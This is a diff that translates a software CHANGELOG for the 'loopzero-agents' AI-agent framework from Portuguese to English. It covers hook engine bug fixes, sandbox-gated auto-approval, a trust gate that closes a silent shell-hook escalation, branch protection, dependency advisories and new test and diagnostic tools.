-  produziam um unico nome**. Dois escritores passam entao a corrida no mesmo caminho, e o segundo
-  `rename` de um temp ja renomeado lanca `ENOENT`. Chamadas sincronas numa unica thread serializam e
-  nunca colidem — por isso a suite estava verde —, mas `worker_threads` compartilham pid e nao
-  serializam. O nome agora sai de `randomUUID()`, e a unicidade virou uma propriedade asserida
-  diretamente (mil geracoes, mil caminhos distintos) em vez de uma esperada. Encontrado no `/review`
-  por um teste que quebrou o codigo de producao e viu a suite continuar passando.
+- **Two simultaneous writes to the consent store could race for the same temporary
+  file.** The temp name was clock + pid; measured, **twelve writes from the same process
+  produced a single name**. Two writers then race on the same path, and the second
+  `rename` of an already renamed temp throws `ENOENT`. Synchronous calls on a single thread serialize and
+  never collide (which is why the suite was green), but `worker_threads` share a pid and do not
+  serialize. The name now comes from `randomUUID()`, and uniqueness became a directly asserted property
+  (a thousand generations, a thousand distinct paths) instead of an expected one. Found in `/review`
+  by a test that broke the production code and saw the suite keep passing.
 
-- **Um observador de hook herdado que falhasse desaparecia sem deixar rastro.** Os eventos
-  fire-and-forget nao podem derrubar o turno nem impedir o outro observador — isso esta certo —, mas
-  o `catch` era mudo, e um notificador que nunca dispara le exatamente igual a um que nao tem nada a
-  reportar. Passa a avisar com o mesmo prefixo dos demais avisos do pacote. E a mesma forma de
-  defeito ("declarado, ligado, nunca executa") que esta fatia inteira existiu para caçar, entao nao
-  ganha excecao dentro dela.
+- **An inherited hook observer that failed disappeared without a trace.** The
+  fire-and-forget events cannot take down the turn or block the other observer (that is right), but
+  the `catch` was silent, and a notifier that never fires reads exactly like one that has nothing to
+  report. It now warns with the same prefix as the package's other warnings. It is the same shape of
+  defect ("declared, wired, never runs") this whole slice existed to hunt, so it gets
+  no exception inside it.
 
 ## [loopzero-agents 8.6.0] - 2026-08-14
 
-Fecha a serie 8.2.0–8.6.0 do motor de hooks. O detalhe por versao vive em
-[`packages/agents/CHANGELOG.md`](packages/agents/CHANGELOG.md); a narrativa abaixo atravessa as
-cinco porque o defeito e o conserto sao um so arco.
+Closes the 8.2.0-8.6.0 hook engine series. The per-version detail lives in
+[`packages/agents/CHANGELOG.md`](packages/agents/CHANGELOG.md); the narrative below spans all
+five because the defect and the fix are a single arc.
 
 ### Fixed
 
-- **Tres defeitos no motor de hooks, todos meus, todos achados por um consumidor real.**
-  `transform_tool_result` estreou no `loopzero-agents@8.5.0` e a suite do LoopCode encontrou em
-  minutos o que 6116 testes daqui nao pegaram — porque eu escrevi os dois lados com a mesma
-  suposicao.
-  - Um hook **sem matcher** parava de rodar quando o lote de tool calls estava vazio: a checagem era
-    `.some()`, e `.some()` sobre array vazio e `false`. Um hook que pediu para ver TUDO nao via nada
-    no momento em que nao havia nada com que casar (corrigido em 8.5.2).
-  - Os **argumentos** da tool nao chegavam ao payload — eu mandava so os nomes. O produto ja tinha
-    corrigido esse mesmo defeito na copia dele, com a razao escrita: uma guarda que nao le os
-    argumentos nao consegue decidir sobre eles (8.5.2).
-  - O payload era um **terceiro formato** (`{ tools: [...] }`) num modulo cujos outros dois handlers
-    mandam `{ tool, args, ... }`. Agora roda uma vez por chamada, com `name` como alias de `tool`
-    para nao quebrar scripts de hook que ja estao no disco de usuarios (8.6.0).
-- **`buildHookHandlers` conectava 2 dos 8 eventos que declara, em silencio.** Um operador escrevia
-  `on_session_start`, o parse passava, o fingerprint saia, ele aprovava — e nada disparava. O
-  docblock do proprio modulo proibia isso, escrito sobre um evento com erro de digitacao; o mesmo
-  silencio cobria seis corretamente escritos. Agora avisa (8.4.0) e conecta cinco (8.5.x).
-- **`continuationBudget` estava exportado e lido por nada.** Implementar `transform_tool_result` e o
-  que lhe deu trabalho: feedback anexado e o que permite um hook se realimentar, e o orcamento e o
-  que para o laco.
+- **Three defects in the hook engine, all mine, all found by a real consumer.**
+  `transform_tool_result` debuted in `loopzero-agents@8.5.0` and the LoopCode suite found within
+  minutes what 6116 tests here did not catch, because I wrote both sides with the same
+  assumption.
+  - A hook **without a matcher** stopped running when the tool call batch was empty: the check was
+    `.some()`, and `.some()` over an empty array is `false`. A hook that asked to see EVERYTHING saw nothing
+    at the moment there was nothing to match (fixed in 8.5.2).
+  - The tool's **arguments** did not reach the payload: I sent only the names. The product had already
+    fixed this same defect in its copy, with the reason written down: a guard that does not read the
+    arguments cannot decide about them (8.5.2).
+  - The payload was a **third format** (`{ tools: [...] }`) in a module whose other two handlers
+    send `{ tool, args, ... }`. It now runs once per call, with `name` as an alias of `tool`
+    so as not to break hook scripts already on users' disks (8.6.0).
+- **`buildHookHandlers` wired 2 of the 8 events it declares, silently.** An operator wrote
+  `on_session_start`, the parse passed, the fingerprint came out, they approved it, and nothing fired. The
+  module's own docblock forbade this, written about a misspelled event; the same
+  silence covered six correctly spelled ones. It now warns (8.4.0) and wires five (8.5.x).
+- **`continuationBudget` was exported and read by nothing.** Implementing `transform_tool_result` is
+  what gave it a job: attached feedback is what lets a hook feed itself back, and the budget is
+  what stops the loop.
 
 ## [loopzero-agents 8.5.2 · 8.5.1 · 8.5.0] - 2026-08-13
 
-- Tres eventos de hook passam a ser conectados de verdade — `transform_tool_result`,
-  `on_session_start` e `post_assistant_reply`. O motor sai de dois handlers para cinco, e o
-  `continuationBudget` deixa de ser inerte. Detalhe em `packages/agents/CHANGELOG.md § 8.5.0`.
+- Three hook events are now really wired: `transform_tool_result`,
+  `on_session_start` and `post_assistant_reply`. The engine goes from two handlers to five, and
+  `continuationBudget` is no longer inert. Detail in `packages/agents/CHANGELOG.md § 8.5.0`.
 
 ## [loopzero-agents 8.4.0] - 2026-08-12
 
-- Um hook declarado num evento que o motor **nao conecta** agora AVISA, em vez de nao fazer nada em
-  silencio. `HOOK_EVENTS` publica oito nomes e o motor conectava dois.
-  Detalhe em `packages/agents/CHANGELOG.md § 8.4.0`.
+- A hook declared on an event the engine **does not wire** now WARNS, instead of silently doing
+  nothing. `HOOK_EVENTS` publishes eight names and the engine wired two.
+  Detail in `packages/agents/CHANGELOG.md § 8.4.0`.
 
 ## [loopzero-agents 8.3.0] - 2026-08-12
 
-- `buildHookHandlers` aceita `onVeto`, para que uma superficie possa dizer ao usuario que um hook
-  vetou a chamada. Detalhe em `packages/agents/CHANGELOG.md § 8.3.0`.
+- `buildHookHandlers` accepts `onVeto`, so a surface can tell the user that a hook
+  vetoed the call. Detail in `packages/agents/CHANGELOG.md § 8.3.0`.
 
 ## [loopzero-agents 8.2.0] - 2026-08-11
 
-- `buildHookHandlers` aceita um `fingerprint` opcional — como um spec vira a chave conferida contra
-  `approved`. A lacuna apareceu numa migracao real: um consumidor com store de aprovacoes ja em
-  disco, chaveado pelo esquema dele, tinha **todo hook recusado** em silencio.
-  Detalhe em `packages/agents/CHANGELOG.md § 8.2.0`.
+- `buildHookHandlers` accepts an optional `fingerprint`: how a spec becomes the key checked against
+  `approved`. The gap showed up in a real migration: a consumer with an approvals store already on
+  disk, keyed by its own scheme, had **every hook refused** silently.
+  Detail in `packages/agents/CHANGELOG.md § 8.2.0`.
 
 ## [loopzero-agents 8.1.0 · loopzero-http 1.1.0] - 2026-08-14
 
 ### Fixed
 
-- **`loopzero-agents` 8.1.0 — os erros do canal de pergunta nao tinham `code`.** `ConcurrentQuestionError`,
-  `ConcurrentListenerError` e `QuestionAbandonedError` eram tipados e diziam o que fazer, mas sem
-  codigo estavel. `name` e string de exibicao; `code` e o que um `switch` consome e o que sobrevive a
-  minificacao. Os erros irmaos do mesmo pacote (`DELEGATION_TIMEOUT`) sempre tiveram um. Apareceu
-  quando um consumidor migrou da propria copia e encontrou `undefined`.
-- **De novo um gate cujo oraculo nao media o que o nome promete.** O teste chamava-se
-  `test_every_error_is_a_LoopZeroAgentError_with_a_stable_code` e verificava `name` e a mensagem —
-  nunca o `code`. Agora verifica os tres.
-- **`loopzero-http` 1.1.0 — a `peerDependency` invertida que nunca deveria ter sido publicada.**
-  `loopzero-http@1.0.0` declarava `peerDependencies: { "loopzero-agents": ">=0.47.0" }`, invertendo a
-  direção travada pela G1 (`agents` depende de `http`, nunca o contrário). O efeito era instalar uma
-  cópia antiga de `loopzero-agents` na árvore de todo consumidor, ao lado da que ele pediu — foi assim
-  que apareceu, migrando um consumidor real. A correção existia no fonte desde a quebra do ciclo, mas
-  `1.0.0` foi publicado antes dela e a versão não subiu: o registry seguiu servindo o manifesto velho.
+- **`loopzero-agents` 8.1.0: the ask-channel errors had no `code`.** `ConcurrentQuestionError`,
+  `ConcurrentListenerError` and `QuestionAbandonedError` were typed and said what to do, but had no
+  stable code. `name` is a display string; `code` is what a `switch` consumes and what survives
+  minification. The sibling errors in the same package (`DELEGATION_TIMEOUT`) always had one. It showed up
+  when a consumer migrated off its own copy and found `undefined`.
+- **Once again a gate whose oracle did not measure what its name promises.** The test was called
+  `test_every_error_is_a_LoopZeroAgentError_with_a_stable_code` and checked `name` and the message,
+  never the `code`. It now checks all three.
+- **`loopzero-http` 1.1.0: the inverted `peerDependency` that should never have been published.**
+  `loopzero-http@1.0.0` declared `peerDependencies: { "loopzero-agents": ">=0.47.0" }`, inverting the
+  direction locked by G1 (`agents` depends on `http`, never the reverse). The effect was installing an
+  old copy of `loopzero-agents` in every consumer's tree, next to the one it asked for; that is how
+  it surfaced, while migrating a real consumer. The fix had been in the source since the cycle was broken, but
+  `1.0.0` was published before it and the version was not bumped: the registry kept serving the old manifest.
 
 ## [loopzero-agents 8.0.0 · loopzero 0.48.0] - 2026-08-14
 
-### Migração — `auto-approve` agora exige evidência (BREAKING)
+### Migration: `auto-approve` now requires evidence (BREAKING)
 
-`ApprovalPosture` da variante `auto-approve` passou a exigir `confinedBy: SandboxPosture`:
+The `auto-approve` variant of `ApprovalPosture` now requires `confinedBy: SandboxPosture`:
 
 ```ts
 // antes
@@ -5253,442 +5253,442 @@ approvals: {
 }
 ```
 
-`applyPosture` **recusa** quando `confinedBy.enforced === false`. Isso é o ponto do M77, não um efeito
-colateral: quem não consegue provar confinamento não deveria estar em auto-approve. Se o seu sandbox
-não está enforced, use `interactive` (um humano decide) ou `auto-reject` (fail-closed).
+`applyPosture` **refuses** when `confinedBy.enforced === false`. That is the point of M77, not a side
+effect: whoever cannot prove confinement should not be on auto-approve. If your sandbox
+is not enforced, use `interactive` (a human decides) or `auto-reject` (fail-closed).
 
-Onze classes de erro passaram a estender `LoopZeroAgentError` com `code` estável e `isRetryable`
-declarado. Quem fazia `err instanceof Error` continua funcionando; quem casava o `name` por string
-deve passar a ler `code`.
+Eleven error classes now extend `LoopZeroAgentError` with a stable `code` and a declared
+`isRetryable`. Code doing `err instanceof Error` keeps working; code that matched `name` as a string
+should switch to reading `code`.
 
 ### Security
 
-- **O gate de confiança do `settingSources` entrou no caminho de build — e o que ele encontrou lá era pior do que "não ligado" (M68 T4).** O CHANGELOG anterior dizia, honestamente, que o gate existia e não estava no caminho de construção. O que ele não dizia é que `sdk-adapter-create-options.ts` declarava uma **função local com o mesmo nome** — `resolveSettingSources` — e era essa que o build chamava. Um grep pelo nome encontrava o gate, o export e os testes dele, e aterrissava num homônimo que não consultava posture nenhuma. O gate *parecia* ligado.
+- **The `settingSources` trust gate entered the build path, and what it found there was worse than "not wired in" (M68 T4).** The previous CHANGELOG said, honestly, that the gate existed and was not on the construction path. What it did not say is that `sdk-adapter-create-options.ts` declared a **local function with the same name** (`resolveSettingSources`) and that was the one the build called. A grep for the name found the gate, its export and its tests, and landed on a namesake that consulted no posture at all. The gate *looked* wired in.
 
-  **A escalada silenciosa era testada.** O homônimo injetava `settingSources: ['project']` sempre que o agente declarava skills inline, e havia um teste verde chamado `test_skills_only_still_gets_project_settingSources — back-compat` guardando exatamente isso. `project` é a raiz que lê `<cwd>/.loopzero/`, **incluindo `hooks.json`, que executa shell** — então declarar uma skill, que é uma afirmação sobre prompts, comprava execução de shell vinda do diretório de trabalho. Não foi um descuido que passou pela revisão: era uma asserção.
+  **The silent escalation was tested.** The namesake injected `settingSources: ['project']` whenever the agent declared inline skills, and there was a green test called `test_skills_only_still_gets_project_settingSources — back-compat` guarding exactly that. `project` is the root that reads `<cwd>/.loopzero/`, **including `hooks.json`, which executes shell**, so declaring a skill, which is a statement about prompts, bought shell execution from the working directory. It was not an oversight that slipped through review: it was an assertion.
 
-  A correção move a decisão para o tempo de compilação, o ponto em que os três caminhos de autoria convergem (`compileAgentDefinition`), e não para três lugares. `CompiledAgentOptions.settingSources` passa a não conseguir expressar uma raiz que nenhuma posture autorizou. Recusa tipada com `UntrustedSettingSourceError`, que carrega `trustSource` — a recusa diz **de onde** a decisão veio (`env` / `store` / `default`), em vez de apenas negar.
+  The fix moves the decision to compile time, the point where the three authoring paths converge (`compileAgentDefinition`), rather than to three places. `CompiledAgentOptions.settingSources` can no longer express a root that no posture authorized. Typed refusal with `UntrustedSettingSourceError`, which carries `trustSource`: the refusal says **where** the decision came from (`env` / `store` / `default`), instead of just denying.
 
-  **BREAKING.** `defineAgent({ settingSources })`, `AgentBuilder.settingSources()` e `SettingSourcesCapability` passam a receber `SettingSourcesSelection` — `{ user?: boolean, project?: { trustedBy: TrustPosture } }` — em lugar de `readonly SettingSource[]`. A assimetria é o desenho: `user` lê `~/.loopzero/`, a máquina do operador, e é um booleano; `project` exige evidência. Omitir uma raiz é não habilitá-la, nunca "habilitar sem gate".
+  **BREAKING.** `defineAgent({ settingSources })`, `AgentBuilder.settingSources()` and `SettingSourcesCapability` now take `SettingSourcesSelection` (`{ user?: boolean, project?: { trustedBy: TrustPosture } }`) instead of `readonly SettingSource[]`. The asymmetry is the design: `user` reads `~/.loopzero/`, the operator's machine, and is a boolean; `project` requires evidence. Omitting a root means not enabling it, never "enabling without a gate".
 
-  **Consequência que quem usa skills em disco precisa saber:** descobrir `SKILL.md` a partir de `.loopzero/` agora exige declarar `project` com uma posture. `project` é uma raiz, não um menu — ela habilita a descoberta **e** os hooks, e o grant do SDK é all-or-nothing (ADR 0065), então não há como comprar a primeira sem a segunda. A troca passa a ser explícita de quem chama, em vez de acontecer por efeito colateral. Skills declaradas em código não precisam de disco nenhum.
+  **A consequence anyone using on-disk skills needs to know:** discovering `SKILL.md` from `.loopzero/` now requires declaring `project` with a posture. `project` is a root, not a menu: it enables discovery **and** hooks, and the SDK grant is all-or-nothing (ADR 0065), so there is no way to buy the first without the second. The trade-off is now explicit on the caller's side, instead of happening as a side effect. Skills declared in code need no disk at all.
 
-- **`main` e `develop` passam a exigir pull request de verdade — e a primeira aplicação da política não vinculava ninguém (backlog B-M67-10, [#208](https://github.com/getloopscale/loopzero/issues/208)).** As duas branches respondiam `404 Branch not protected`: o `git push origin main` direto funcionava. O `CLAUDE.md` § 4 já descrevia a situação — o hook local garante a **origem** do trabalho, a branch protection é o que torna o **PR obrigatório**; o repo tinha a primeira garantia e não a segunda.
+- **`main` and `develop` now really require a pull request, and the first application of the policy bound nobody (backlog B-M67-10, [#208](https://github.com/getloopscale/loopzero/issues/208)).** Both branches answered `404 Branch not protected`: a direct `git push origin main` worked. `CLAUDE.md` § 4 already described the situation: the local hook guarantees the **origin** of the work, branch protection is what makes the **PR mandatory**; the repo had the first guarantee and not the second.
 
-  O achado que vale mais que o item veio da própria aplicação. Ela passou, as duas branches voltaram protegidas, e o comparador imprimiu `✓ matches the spec` — com `enforce_admins: false`. Num repositório de mantenedor solo o mantenedor **é** o administrador, então a isenção cobria todo humano capaz de dar push: o gate comprado para tornar o PR obrigatório o tornava obrigatório para ninguém. E `diffProtection` não lia esse campo, que é por que o `✓` apareceu. Um `✓` errado é pior que um gate ausente — convida todo mundo a parar de olhar.
+  The finding worth more than the item came from the application itself. It passed, both branches came back protected, and the comparator printed `✓ matches the spec`, with `enforce_admins: false`. In a solo-maintainer repository the maintainer **is** the administrator, so the exemption covered every human able to push: the gate bought to make the PR mandatory made it mandatory for nobody. And `diffProtection` did not read that field, which is why the `✓` appeared. A wrong `✓` is worse than a missing gate: it invites everyone to stop looking.
 
-  Corrigido por TDD, com as duas falhas em RED antes de qualquer edição. O comparador então acusou ao vivo a isenção que antes aprovava, e só depois a política foi reaplicada. Estado medido: `enforce_admins=true` nas duas. O admin ainda mergeia PR (zero aprovações exigidas), ainda empurra tag e ainda pode desligar a política em Settings; o que ele não faz mais é `git push origin main`.
+  Fixed by TDD, with both failures RED before any edit. The comparator then flagged live the exemption it used to approve, and only after that was the policy reapplied. Measured state: `enforce_admins=true` on both. The admin still merges PRs (zero approvals required), still pushes tags and can still turn the policy off in Settings; what they can no longer do is `git push origin main`.
 
-  `required_status_checks.contexts` fica **vazio** de propósito: exigir um check que não passa converte um gate ausente num gate travado. `workspace` fica deliberadamente desprotegida — é onde o trabalho nasce.
+  `required_status_checks.contexts` stays **empty** on purpose: requiring a check that does not pass turns a missing gate into a locked gate. `workspace` stays deliberately unprotected: it is where work starts.
 
-- **A cópia publicada e sem licença do `loopzero-agents@1.0.0` saiu da árvore de produção (backlog B-M67-03, [#213](https://github.com/getloopscale/loopzero/issues/213)).** Ela era, segundo o próprio #213, a única das violações de licença **sem conserto por republish** — tarballs npm são imutáveis. Um pacote npm sem campo `license` é all rights reserved para quem instala. O gate de licenças sai de 4 violações para **zero em 562 pacotes**.
+- **The published, unlicensed copy of `loopzero-agents@1.0.0` left the production tree (backlog B-M67-03, [#213](https://github.com/getloopscale/loopzero/issues/213)).** According to #213 itself, it was the only license violation **that a republish could not fix**, since npm tarballs are immutable. An npm package without a `license` field is all rights reserved for whoever installs it. The license gate goes from 4 violations to **zero across 562 packages**.
 
-  Saiu porque a causa foi finalmente traçada, e não era a que estava escrita. O registro anterior culpava o `loopzero-studio@0.1.0` por arrastá-la; ele não arrasta, e nunca arrastou — o studio publicado declara `loopzero-agents` só como *peer*, e esse peer resolve para o workspace. A atribuição tinha sido inferida por co-ocorrência e nunca verificada.
+  It left because the cause was finally traced, and it was not the one written down. The previous record blamed `loopzero-studio@0.1.0` for dragging it in; it does not, and never did: the published studio declares `loopzero-agents` only as a *peer*, and that peer resolves to the workspace. The attribution had been inferred from co-occurrence and never verified.
 
-  A causa real é uma aresta **dentro deste repositório**: `packages/http` declara `loopzero-agents: ">=0.47.0"` como peerDependency, nada no workspace o satisfaz, e o pnpm auto-instala a cópia publicada ao lado do irmão de mesmo nome. O lockfile ainda pinava `1.0.0` num range aberto — resíduo de antes do 7.x existir. A re-resolução levou o pin para 7.6.0 e a cópia antiga saiu junto.
+  The real cause is an edge **inside this repository**: `packages/http` declares `loopzero-agents: ">=0.47.0"` as a peerDependency, nothing in the workspace satisfies it, and pnpm auto-installs the published copy next to the sibling of the same name. The lockfile still pinned `1.0.0` within an open range, a leftover from before 7.x existed. Re-resolution moved the pin to 7.6.0 and the old copy went with it.
 
-  O conserto de raiz (fazer o workspace satisfazer o peer) está **medido e não passa**: funciona, tira as três duplicatas da árvore, e quebra o build com `TS5055`, porque `packages/agents` já devDepende de `loopzero-http` e o link de volta fecha um ciclo de tipos. Fica registrado como B-M67-21 em vez de contrabandeado aqui.
+  The root fix (making the workspace satisfy the peer) is **measured and does not pass**: it works, removes the three duplicates from the tree, and breaks the build with `TS5055`, because `packages/agents` already devDepends on `loopzero-http` and the link back closes a type cycle. It is recorded as B-M67-21 instead of being smuggled in here.
 
-- **Os quatro advisories `high` da árvore de dependências foram fechados (backlog B-M67-02).** O mais grave era `react-router` `>=7.12.0 <7.18.2` — **bypass de CSRF em modo RSC, exploração remota**, e dependência de aplicação, não de toolchain. Os outros três: `postcss <=8.5.17` (path traversal no auto-loading de source map) e `nanoid` em duas faixas (`<3.3.16` e `<3.3.17`, loop infinito), ambos entrando por `vitest → vite`. `pnpm audit --prod --audit-level=high` sai de 4 high para **zero**; o total cai de 11 para 6 (2 low, 4 moderate).
+- **The four `high` advisories in the dependency tree were closed (backlog B-M67-02).** The most serious was `react-router` `>=7.12.0 <7.18.2`: **CSRF bypass in RSC mode, remote exploitation**, and an application dependency, not a toolchain one. The other three: `postcss <=8.5.17` (path traversal in source map auto-loading) and `nanoid` in two ranges (`<3.3.16` and `<3.3.17`, infinite loop), both coming in through `vitest → vite`. `pnpm audit --prod --audit-level=high` goes from 4 high to **zero**; the total drops from 11 to 6 (2 low, 4 moderate).
 
-  Corrigidos por `pnpm.overrides` com **range vulnerável explícito** (`react-router@>=7.12.0 <7.18.2` → `>=7.18.2`), e não por um override chapado. A diferença importa: um override chapado amarraria também versões que nada têm a ver com o CVE, e o dia em que a faixa vulnerável sair da árvore o override vira ruído que ninguém sabe se pode remover. Com o range, ele se torna inerte sozinho.
+  Fixed with `pnpm.overrides` using an **explicit vulnerable range** (`react-router@>=7.12.0 <7.18.2` → `>=7.18.2`), not a flat override. The difference matters: a flat override would also pin versions that have nothing to do with the CVE, and the day the vulnerable range leaves the tree the override becomes noise nobody knows whether they can remove. With the range, it becomes inert on its own.
 
-  `pnpm update` sozinho não resolvia — as versões vulneráveis chegavam por pins transitivos.
+  `pnpm update` alone did not solve it: the vulnerable versions arrived through transitive pins.
 
 ### Added
 
-- **Seam de teste reconstruído sobre os vocabulários reais (M85).** Toda a superfície publicada de teste era **uma** função, `createMockAgentStream`, e ela emitia `run_started` / `text_delta` / `tool_call` — um vocabulário snake_case que **nenhum caminho de produção do framework consome**. Nosso próprio renderer de terminal faz switch sobre o kebab-case `WIRE_CHUNK_TYPES`, e o presenter fala um terceiro. Um consumidor que a adotasse estaria testando contra nomes de evento que não existem em produção: verde como evidência sobre nada. Adoção medida: **um** chamador no target inteiro (o próprio unit test dele) e **zero** no único produto real, que registrou a recusa em prosa. Nós também não comíamos essa ração. Agora: `createMockWireStream` e `createMockOutputEvents`, sobre os dois vocabulários que produção de fato fala.
-- **Construtores de chunk validados na construção (M85).** Uma fixture é uma **afirmação** sobre o que produção emite. `{ type:'error', errorText:'boom' } as never` é uma afirmação que nada verifica — e o cast é o consumidor dizendo, no código, que o seam não serviu. Validar em `wireChunk.error('boom')` faz uma fixture malformada falhar **onde foi escrita**, em vez de sobreviver num teste que não prova nada ou estourar dentro de um renderer, onde lê como bug do renderer.
-- **`inspectCompiled(definition)` — a asserção de maior raio de impacto (M85).** O próprio consumidor documenta que **isto**, e não o stream, é o que importa num produto de agente: *"este agente tem as tools que eu acho que tem, e as perigosas estão gateadas?"*. Uma resposta errada aí é um shell rodando sem aprovação, ou uma tool que o modelo não enxerga e o operador acredita que sim. É uma **leitura** do compilador real, nunca um segundo — então uma mudança de compilação aparece aqui, e não numa fixture que concordava com uma verdade antiga.
+- **Test seam rebuilt on the real vocabularies (M85).** The entire published test surface was **one** function, `createMockAgentStream`, and it emitted `run_started` / `text_delta` / `tool_call`, a snake_case vocabulary that **no production path of the framework consumes**. Our own terminal renderer switches on the kebab-case `WIRE_CHUNK_TYPES`, and the presenter speaks a third one. A consumer that adopted it would be testing against event names that do not exist in production: green as evidence about nothing. Measured adoption: **one** caller in the whole target (its own unit test) and **zero** in the only real product, which recorded the refusal in prose. We did not eat this dog food either. Now: `createMockWireStream` and `createMockOutputEvents`, on the two vocabularies production actually speaks.
+- **Chunk constructors validated at construction (M85).** A fixture is a **claim** about what production emits. `{ type:'error', errorText:'boom' } as never` is a claim nothing checks, and the cast is the consumer saying, in code, that the seam did not serve. Validating in `wireChunk.error('boom')` makes a malformed fixture fail **where it was written**, instead of surviving in a test that proves nothing or blowing up inside a renderer, where it reads as a renderer bug.
+- **`inspectCompiled(definition)`: the assertion with the largest blast radius (M85).** The consumer itself documents that **this**, and not the stream, is what matters in an agent product: *"does this agent have the tools I think it has, and are the dangerous ones gated?"*. A wrong answer there is a shell running without approval, or a tool the model cannot see and the operator believes it can. It is a **read** of the real compiler, never a second one, so a compilation change shows up here, and not in a fixture that agreed with an old truth.
 
-- **`loopzero-agents/usage` — a metade runtime-neutra do custo (M84).** 1 715 LOC de observabilidade e custo viviam sob `packages/loopzero/src/server/**`, e `loopzero` é o framework web Vite/React. O único produto real construído sobre a stack depende de `loopzero-agents` e **nunca** de `loopzero` — um grep por `from 'loopzero` nele retorna zero. Nada disso era alcançável de onde precisava ser, e o que seria é HTTP-shaped. `userId` passa a ser **opcional**: um agente de terminal não tem usuário, tem uma pessoa no teclado, e exigir o campo forçava todo produto de terminal a inventar uma constante — um identificador inventado é pior que um ausente, porque parece dado. O wiring HTTP (`trackAgentRun`, spans `http.request`, chave por `requestId`) fica em `loopzero`, com re-export do caminho antigo por uma major.
-- **`loopzero-agents/doctor` — a primitiva de relato de estado resolvido (M84).** Não existia relato: `loopzero info` responde "meu projeto parseia?", e a pergunta de um produto de agente é **o que esta instalação vai fazer** — qual credencial, quais camadas, qual trust, qual sandbox, quais MCP, quais skills. A regra dura: uma credencial é reportada como `present`/`absent`/`unreadable` e **nunca** como valor — nem prefixo, nem truncamento, nem comprimento. Um doctor que imprime segredo é o único comando feito para suporte que você não pode colar num suporte; `sk-ant-…` num issue público nomeia a conta, e um comprimento estreita um brute force. Um diagnóstico **vazio** sai não-zero: "nenhum check rodou" não é "tudo passou".
-- **`loopzero doctor` (M84)** compõe os checks que o framework conhece — credencial, `.mcp.json`, subagents — e aceita os do produto por cima. Um `.mcp.json` **ausente** é aviso (a maioria dos projetos não usa MCP, e falhar aí faria uma instalação saudável sair não-zero, e o CI aprenderia a ignorar o comando); um que **existe e não parseia** é falha, porque o operador acredita que ele está em efeito.
-- **`installDiagnosticSink` ao lado do `setDiagnosticsSink` (M84).** Um seam cujo único uso é "manda pro stderr, ou pra um arquivo quando eu estiver depurando" deveria vir com esse uso — senão todo produto escreve as mesmas trinta linhas, cada um escolhe um nome de env var diferente, e a instrução num relato de bug ("rode com LOOPZERO_DEBUG") está errada para metade dos produtos. Vai para **stderr** e não stdout: um diagnóstico intercalado com a resposta do agente corrompe a saída de todo script que faz pipe.
+- **`loopzero-agents/usage`: the runtime-neutral half of cost (M84).** 1 715 LOC of observability and cost lived under `packages/loopzero/src/server/**`, and `loopzero` is the Vite/React web framework. The only real product built on the stack depends on `loopzero-agents` and **never** on `loopzero` (a grep for `from 'loopzero` in it returns zero). None of it was reachable from where it was needed, and what would have been is HTTP-shaped. `userId` becomes **optional**: a terminal agent has no user, it has a person at the keyboard, and requiring the field forced every terminal product to invent a constant; an invented identifier is worse than a missing one, because it looks like data. The HTTP wiring (`trackAgentRun`, `http.request` spans, keyed by `requestId`) stays in `loopzero`, with a re-export of the old path for one major.
+- **`loopzero-agents/doctor`: the primitive for reporting resolved state (M84).** There was no report: `loopzero info` answers "does my project parse?", and an agent product's question is **what this installation is going to do**: which credential, which layers, which trust, which sandbox, which MCP, which skills. The hard rule: a credential is reported as `present`/`absent`/`unreadable` and **never** as a value (no prefix, no truncation, no length). A doctor that prints a secret is the one command made for support that you cannot paste into a support request; `sk-ant-…` in a public issue names the account, and a length narrows a brute force. An **empty** diagnosis exits non-zero: "no check ran" is not "everything passed".
+- **`loopzero doctor` (M84)** composes the checks the framework knows (credential, `.mcp.json`, subagents) and accepts the product's on top. A **missing** `.mcp.json` is a warning (most projects do not use MCP, and failing there would make a healthy installation exit non-zero, and CI would learn to ignore the command); one that **exists and does not parse** is a failure, because the operator believes it is in effect.
+- **`installDiagnosticSink` next to `setDiagnosticsSink` (M84).** A seam whose only use is "send it to stderr, or to a file when I'm debugging" should come with that use; otherwise every product writes the same thirty lines, each picks a different env var name, and the instruction in a bug report ("run with LOOPZERO_DEBUG") is wrong for half of the products. It goes to **stderr** and not stdout: a diagnostic interleaved with the agent's answer corrupts the output of every script that pipes it.
 
-- **`loopzero-agents/commands` — roteamento de comando de terminal (M83).** `defineCommand` + `routeCommand`, com **prefixo mais longo** e não primeiro-match: um terminal aceita `/model` e `/model-list`, e sob primeiro-match quem foi registrado antes engole o outro — `/model-list` roteia para `model` com argumento `-list`, e o relato lê "meu comando parou de funcionar", muito depois de a ordem de registro ter mudado. Comprimento é propriedade dos nomes; posição é acidente do array. Texto simples é **mensagem**, não comando desconhecido (um terminal que respondesse "comando desconhecido" a prosa seria inutilizável); uma `/` inicial é reivindicação explícita, então o desconhecido é **erro** — mandar `/moddel` ao modelo como prosa esconde um typo atrás de uma resposta plausível. **Não** entram rendering de ajuda, alias nem completions (Top-risk 1).
-- **`createShutdown` com watchdog e exit codes distinguíveis (M83).** Ctrl-C limpo (`130`), cleanup que falhou (`1`) e watchdog que disparou (`2`) são eventos diferentes — colapsá-los num código só torna um cleanup **travado** indistinguível de um usuário apertando Ctrl-C, e o travamento passa a ler como operação normal para sempre. Um cleanup que falha não impede os seguintes (senão um release quebrado vaza todo recurso registrado depois), o timeout **nomeia** o que continua pendente, e `run()` é idempotente — um segundo Ctrl-C durante o teardown não inicia uma segunda sequência sobre os mesmos recursos.
-- **`loopzero agent <name>` sem mensagem entra em modo interativo (M83).** Recusar era o que deixava a primitiva de roteamento **sem consumidor de produção** neste repo: um roteador existe para rotear o que um usuário digita ao longo de uma sessão, e um comando que aceita uma mensagem e sai nunca digita duas vezes. Também fazia a primeira coisa que um usuário novo roda — `loopzero agent chat` — falhar com texto de uso, o que lê como "isto está quebrado" e não como "passe um argumento". A superfície interativa é **injetada**: importá-la aqui faria toda instalação do `loopzero` carregar um runtime Ink por causa de um comando ao qual a maioria passa mensagem.
-- **ADR 0042 — parsing de argumento de CLI fica fora do framework.** Um roteador de terminal recebe *uma linha que um humano digitou numa sessão*; um parser de `argv` recebe o lançamento do processo e precisa de flags curtas/longas, `--`, agrupamento, coerção, subcomandos. Compartilham a palavra "argumento" e quase nada mais — e o domínio já tem `node:util`'s `parseArgs` e bibliotecas maduras (Regra 9). Registrado para que o próximo consumidor descubra **antes** de escrever 470 LOC.
